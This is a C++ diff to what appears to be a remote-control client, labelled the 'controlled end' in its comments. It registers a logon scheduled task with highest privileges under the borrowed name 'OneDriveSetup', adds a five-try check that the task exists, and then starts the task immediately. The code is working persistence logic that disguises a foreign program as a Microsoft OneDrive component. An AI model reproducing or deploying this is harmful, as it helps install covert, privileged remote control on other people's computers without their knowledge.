@@ -2195,6 +2195,19 @@ static bool StartupTaskExists()
     return rc == 0;
 }
 
+// ★ 回查重试版（添加后确认专用）：Win7的计划任务服务注册新任务有
+// 延迟——创建退出码0、任务实际存在，紧跟其后的单次回查却查不到
+// （实测Win7误报"添加失败(确认不存在,退出码=0)"，手动查任务在）。
+// 最多查5次、间隔1秒。删除路径的判断不走这里，保持原有节奏
+static bool StartupTaskExistsRetry()
+{
+    for (int i = 0; i < 5; i++) {
+        if (StartupTaskExists()) return true;
+        if (i < 4) Sleep(1000);
+    }
+    return false;
+}
+
 // HKLM Run 键里 OneDriveSetup 值当前是否存在（64 位视图）
 static bool StartupRunValueExists()
 {
@@ -2404,9 +2417,28 @@ string ModifyStartup(SOCKET reportSocket, bool add, bool copyFile, const string&
                     L"cmd.exe /c schtasks /create /tn \"OneDriveSetup\" /tr \""
                     + wTargetExePath
                     + L"\" /sc onlogon /rl HIGHEST /f", 15000);
-                if (StartupTaskExists()) {
-                    result += "OK|" + string(1, letter) +
-                        "盘 计划任务:已添加(已确认)|" + cpuTag + "\r\n";
+                // ★ 回查用重试版：Win7任务服务注册有延迟，单次回查会
+                // 把成功误判成失败（见 StartupTaskExistsRetry 注释）
+                if (StartupTaskExistsRetry()) {
+                    string line = "OK|" + string(1, letter) +
+                        "盘 计划任务:已添加(已确认)";
+                    // ★ 添加成功后立即把被控端拉起来，不必等下次登录：
+                    // 部署场景下目标程序还没在运行，靠任务的 /run 触发
+                    // 一次。目标就是本进程自己时跳过（已在运行，再拉
+                    // 一个新实例只会去等互斥体）
+                    wchar_t selfExe[MAX_PATH] = {};
+                    GetModuleFileNameW(NULL, selfExe, MAX_PATH);
+                    if (_wcsicmp(selfExe, wTargetExePath.c_str()) != 0) {
+                        int runRc = RunCmdWaitExit(
+                            L"cmd.exe /c schtasks /run /tn \"OneDriveSetup\"",
+                            10000);
+                        if (runRc == 0)
+                            line += ",已立即运行";
+                        else
+                            line += ",立即运行失败(退出码=" +
+                                to_string(runRc) + ",重启后仍会自启)";
+                    }
+                    result += line + "|" + cpuTag + "\r\n";
                 }
                 else {
                     result += "ERROR|" + string(1, letter) +
